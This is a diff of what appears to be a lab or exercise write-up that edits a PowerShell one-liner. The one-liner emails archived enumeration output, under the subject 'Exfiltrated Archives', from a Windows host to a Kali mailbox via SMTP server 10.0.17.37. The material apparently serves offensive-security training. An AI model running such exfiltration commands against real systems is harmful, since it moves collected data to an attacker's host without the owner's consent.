@@ -382,7 +382,7 @@ python3 /tmp/extract_smtp.py
 
 From Windows, run this one liner:
 ```
-Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_output_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.37 -Port 25
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\enum_stage1.7z","C:\temp\enum_stage2.tar.gz","C:\temp\enum_stage3.zip","C:\temp\enum_stage4.cab" -SmtpServer 10.0.17.37 -Port 25
 ```
 
 [Video Demo](url)
